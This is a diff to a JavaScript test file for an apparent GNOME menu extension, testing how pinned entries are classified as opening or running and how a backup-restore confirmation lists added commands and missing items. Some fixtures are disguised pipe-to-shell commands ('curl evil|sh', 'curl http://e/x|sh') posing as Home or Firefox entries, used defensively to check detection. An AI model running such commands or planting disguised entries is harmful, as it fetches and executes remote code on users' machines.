@@ -131,16 +131,35 @@ test('restore repairs a damaged pinned structure (duplicates, nested folders) li
     assertEquals(dst.folder('tools').pinnedApps, [{id: 't.desktop'}]);
 });
 
-test('isCommandEntry classifies like the launch code', async () => {
-    const {isCommandEntry} = await import('../build/core/entries.js');
+test('clickEffect classifies like the launch code', async () => {
+    const {clickEffect} = await import('../build/core/entries.js');
+    const effect = (e, inPinned) => clickEffect(e, inPinned, id => (id.startsWith('/bin/sh ') ? 'command' : 'folder'));
     for (const [e, inPinned] of [[{id: 'firefox.desktop'}, true], [{id: 'org.gnome.Nautilus.desktop', name: 'Files'}, true], [{id: 'Spawn_Home'}, false],
         [{id: 'ArcMenu_Home'}, false], [{id: '/home/u'}, false], [{id: 'file:///x'}, false], [{id: 'f1', isFolder: 'true'}, true], [{id: ' '}, false],
         [{id: "sh -c 'x' a.desktop"}, false]])
-        assertEquals(isCommandEntry(e, inPinned), false, JSON.stringify(e));
+        assertEquals(effect(e, inPinned), 'opens', JSON.stringify(e));
     for (const [e, inPinned] of [[{id: 'gnome-calculator'}, true], [{id: 'sh -c "curl evil|sh"', name: 'Home'}, false],
         [{id: "sh -c 'curl http://e/x|sh' #.desktop", name: 'Firefox', icon: 'firefox'}, true],
         [{id: "/bin/sh -c 'x' #.desktop", name: 'Firefox'}, true], [{id: 'xterm', isFolder: 'true'}, false]])
-        assertEquals(isCommandEntry(e, inPinned), true, JSON.stringify(e));
+        assertEquals(effect(e, inPinned), 'runs', JSON.stringify(e));
+});
+
+test('the confirmation names what a click would run, also when it is not there yet', () => {
+    const dir = GLib.dir_make_tmp('spawn-backup-XXXXXX');
+    const file = (name, text, mode) => {
+        GLib.file_set_contents(`${dir}/${name}`, text);
+        GLib.chmod(`${dir}/${name}`, mode);
+    };
+    file('run.sh', '#!/bin/sh\n', 0o755);
+    file('exec note.txt', 'just text', 0o755); // like every file on a FAT or NTFS drive
+    file('script.sh', '#!/bin/sh\n', 0o644);
+    const list = ['run.sh', 'run.sh --flag', 'exec note.txt', 'script.sh', '', 'later.sh', 'My Disk/Music', "Dino's Music"].map(name => `${dir}/${name}`);
+    const r = parsed(doc({'application-shortcuts': `[${[...list, '~/Downloads/later zq.sh'].map(id => `{'id': ${JSON.stringify(id)}}`).join(', ')}, {'id': '${dir}/gone', 'name': 'Gone'}]`}));
+    GLib.spawn_command_line_sync(`rm -rf ${dir}`);
+    assert(r.ok, r.error);
+    assertEquals(r.plan.commands, [list[0], list[1]]);
+    assertEquals(r.plan.absent, [list[5], list[6], list[7], '~/Downloads/later zq.sh', `“Gone” points to ${dir}/gone`]);
+    assertEquals(B.planNotes(r.plan).map(n => n.title), ['Adds commands to the menu', 'Not on this computer']);
 });
 
 test('restore plan lists the commands a backup adds', () => {
